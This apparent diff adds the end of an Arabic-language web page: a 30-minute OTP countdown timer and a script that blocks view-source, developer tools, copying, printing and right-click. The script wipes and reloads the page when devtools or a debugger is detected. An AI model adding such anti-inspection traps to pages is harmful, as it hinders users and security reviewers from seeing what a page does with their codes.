+  const toAr = s => s.replace(/\d/g, d => '٠١٢٣٤٥٦٧٨٩'[d]);
+  let remaining = 30 * 60;
+  const otpTimerEl = document.getElementById('otpTimer');
+
+  setInterval(() => {
+    if (remaining <= 0) { otpTimerEl.textContent = '٠٠:٠٠'; return; }
+    remaining--;
+    const m = String(Math.floor(remaining / 60)).padStart(2, '0');
+    const s = String(remaining % 60).padStart(2, '0');
+    otpTimerEl.textContent = toAr(m + ':' + s);
+  }, 1000);
+</script>
+
+<!-- ====================================================== -->
+<!-- ==============  سكربت الحماية (كما هو)  ============== -->
+<!-- ====================================================== -->
+<script>
+(function() {
+    'use strict';
+
+    function preventCtrlU(e) {
+        const key = e.key.toLowerCase ? e.key.toLowerCase() : String.fromCharCode(e.keyCode || e.which).toLowerCase();
+        const ctrlOrMeta = e.ctrlKey || e.metaKey;
+
+        if (ctrlOrMeta && (key === 'u' || e.keyCode === 85)) {
+            e.preventDefault(); e.stopPropagation(); e.stopImmediatePropagation(); e.returnValue = false;
+            showNotice('❌ عرض الكود المصدري غير مسموح.');
+            return false;
+        }
+        return true;
+    }
+
+    document.addEventListener('keydown', preventCtrlU, true);
+    document.addEventListener('keyup', preventCtrlU, true);
+    window.addEventListener('keydown', preventCtrlU, true);
+    window.addEventListener('keyup', preventCtrlU, true);
+    document.addEventListener('keypress', preventCtrlU, true);
+
+    document.onkeydown = function(e) {
+        e = e || window.event;
+        const key = e.key ? e.key.toLowerCase() : String.fromCharCode(e.keyCode || e.which).toLowerCase();
+        const ctrlOrMeta = e.ctrlKey || e.metaKey;
+        if (ctrlOrMeta && (key === 'u' || e.keyCode === 85)) {
+            e.preventDefault(); e.returnValue = false;
+            showNotice('❌ عرض الكود المصدري غير مسموح.');
+            return false;
+        }
+        return true;
+    };
+
+    document.onkeyup = function(e) {
+        e = e || window.event;
+        const key = e.key ? e.key.toLowerCase() : String.fromCharCode(e.keyCode || e.which).toLowerCase();
+        const ctrlOrMeta = e.ctrlKey || e.metaKey;
+        if (ctrlOrMeta && (key === 'u' || e.keyCode === 85)) {
+            e.preventDefault(); e.returnValue = false;
+            return false;
+        }
+        return true;
+    };
+
+    document.addEventListener('keydown', function(e) {
+        const key = e.key ? e.key.toLowerCase() : String.fromCharCode(e.keyCode || e.which).toLowerCase();
+        const ctrlOrMeta = e.ctrlKey || e.metaKey;
+
+        if (key === 'f12' || e.keyCode === 123) { e.preventDefault(); e.stopPropagation(); e.stopImmediatePropagation(); showNotice('❌ أدوات المطور غير مسموح بها.'); return false; }
+        if (ctrlOrMeta && e.shiftKey && (key === 'i' || e.keyCode === 73)) { e.preventDefault(); e.stopPropagation(); e.stopImmediatePropagation(); showNotice('❌ أدوات المطور غير مسموح بها.'); return false; }
+        if (ctrlOrMeta && e.shiftKey && (key === 'j' || e.keyCode === 74)) { e.preventDefault(); e.stopPropagation(); e.stopImmediatePropagation(); showNotice('❌ وحدة التحكم غير مسموح بها.'); return false; }
+        if (ctrlOrMeta && e.shiftKey && (key === 'c' || e.keyCode === 67)) { e.preventDefault(); e.stopPropagation(); e.stopImmediatePropagation(); showNotice('❌ فحص العنصر غير مسموح.'); return false; }
+        if (ctrlOrMeta && (key === 's' || e.keyCode === 83)) { e.preventDefault(); e.stopPropagation(); e.stopImmediatePropagation(); showNotice('❌ حفظ الصفحة غير مسموح.'); return false; }
+        if (ctrlOrMeta && (key === 'p' || e.keyCode === 80)) { e.preventDefault(); e.stopPropagation(); e.stopImmediatePropagation(); showNotice('❌ الطباعة غير مسموحة.'); return false; }
+        if (ctrlOrMeta && e.shiftKey && (key === 'p' || e.keyCode === 80)) { e.preventDefault(); e.stopPropagation(); e.stopImmediatePropagation(); return false; }
+        if (ctrlOrMeta && (key === 'u' || e.keyCode === 85)) { e.preventDefault(); e.stopPropagation(); e.stopImmediatePropagation(); showNotice('❌ عرض الكود المصدري غير مسموح.'); return false; }
+        if (key === 'printscreen' || e.keyCode === 44) { e.preventDefault(); e.stopPropagation(); showNotice('❌ طباعة الشاشة غير مسموحة.'); return false; }
+
+    }, { capture: true, passive: false });
+
+    document.addEventListener('contextmenu', function(e) {
+        e.preventDefault(); e.stopPropagation(); e.stopImmediatePropagation();
+        showNotice('❌ القائمة المنسدلة غير مسموحة.');
+        return false;
+    }, { capture: true, passive: false });
+
+    window.addEventListener('contextmenu', function(e) {
+        e.preventDefault(); e.stopPropagation(); e.stopImmediatePropagation();
+        return false;
+    }, { capture: true, passive: false });
+
+    ['copy', 'cut'].forEach(function(eventType) {
+        document.addEventListener(eventType, function(e) {
+            if (e.target.tagName === 'INPUT' || e.target.tagName === 'TEXTAREA') return true;
+            e.preventDefault(); e.stopPropagation(); e.stopImmediatePropagation();
+            showNotice('❌ ' + (eventType === 'copy' ? 'النسخ' : 'القص') + ' غير مسموح.');
+            return false;
+        }, { capture: true, passive: false });
+    });
+
+    document.addEventListener('selectstart', function(e) {
+        if (e.target.tagName === 'INPUT' || e.target.tagName === 'TEXTAREA') return true;
+        e.preventDefault(); e.stopPropagation();
+        return false;
+    }, { capture: true, passive: false });
+
+    document.addEventListener('dragstart', function(e) {
+        e.preventDefault(); e.stopPropagation();
+        return false;
+    }, { capture: true, passive: false });
+
+    if (window.location.protocol === 'view-source:') {
+        window.location.href = window.location.href.replace('view-source:', '');
+    }
+
+    (function() {
+        if (document.documentElement.outerHTML.includes('view-source')) {
+            window.location.reload();
+        }
+    })();
+
+    let devtoolsOpen = false;
+    const element = new Image();
+
+    Object.defineProperty(element, 'id', {
+        get: function() {
+            devtoolsOpen = true;
+            document.body.innerHTML = '';
+            document.write('<h1 style="text-align:center;color:#dc3545;margin-top:50px;">🚫 تم اكتشاف محاولة فتح أدوات المطور</h1>');
+            setTimeout(function() { window.location.reload(); }, 1500);
+        }
+    });
+
+    setInterval(function() {
+        devtoolsOpen = false;
+        console.log(element);
+        console.clear();
+        if (devtoolsOpen) {
+            document.body.innerHTML = '';
+            document.write('<h1 style="text-align:center;color:#dc3545;margin-top:50px;">🚫 تم اكتشاف محاولة فتح أدوات المطور</h1>');
+            setTimeout(function() { window.location.reload(); }, 1500);
+        }
+    }, 1000);
+
+    function blockDebugger() {
+        const start = performance.now();
+        debugger;
+        const end = performance.now();
+        if (end - start > 100) {
+            document.body.innerHTML = '';
+            document.write('<h1 style="text-align:center;color:#dc3545;margin-top:50px;">🚫 تم اكتشاف محاولة اختراق</h1>');
+            setTimeout(function() { window.location.reload(); }, 1500);
+        }
+    }
+
+    setInterval(blockDebugger, 1000);
+
+    function showNotice(message) {
+        const existing = document.getElementById('securityNotice');
+        if (existing) existing.remove();
+
+        const notice = document.createElement('div');
+        notice.id = 'securityNotice';
+        notice.style.cssText = `
+            position: fixed; bottom: 100px; left: 50%; transform: translateX(-50%);
+            z-index: 9999999; background: #dc3545; color: #fff; padding: 14px 28px;
+            border-radius: 12px; font-family: 'Cairo', 'Tajawal', sans-serif;
+            font-size: 15px; font-weight: 600; box-shadow: 0 8px 30px rgba(0,0,0,0.4);
+            max-width: 90%; text-align: center; animation: slideUp 0.3s ease;
+            pointer-events: none; border: 2px solid rgba(255,255,255,0.2);
+        `;
+        notice.textContent = message;
+
+        const style = document.createElement('style');
+        style.textContent = `
+            @keyframes slideUp {
+                from { transform: translateX(-50%) translateY(30px); opacity: 0; }
+                to { transform: translateX(-50%) translateY(0); opacity: 1; }
+            }
+        `;
+        document.head.appendChild(style);
+        document.body.appendChild(notice);
+
+        setTimeout(() => {
+            notice.style.opacity = '0';
+            notice.style.transition = 'opacity 0.4s ease';
+            setTimeout(() => notice.remove(), 400);
+        }, 3000);
+    }
+
+    const styleSheet = document.createElement('style');
+    styleSheet.textContent = `
+        * {
+            -webkit-user-select: none !important; -moz-user-select: none !important;
+            -ms-user-select: none !important; user-select: none !important;
+            -webkit-touch-callout: none !important; -webkit-user-drag: none !important;
+        }
+        input, textarea {
+            -webkit-user-select: text !important;
+            user-select: text !important;
+        }
+        img, video, canvas, svg {
+            -webkit-user-drag: none !important; user-drag: none !important;
+            pointer-events: none !important;
+        }
+    `;
+    document.head.appendChild(styleSheet);
+
+    console.log('%c✅ نظام الحماية يعمل بكامل قوته - Ctrl+U معطل', 'font-size: 18px; color: #1a9ea0; font-weight: bold;');
+    console.log('%c⚠️ جميع محاولات فتح أدوات المطور ممنوعة', 'font-size: 14px; color: #dc3545;');
+
+})();
+</script>
+</body>
+</html>
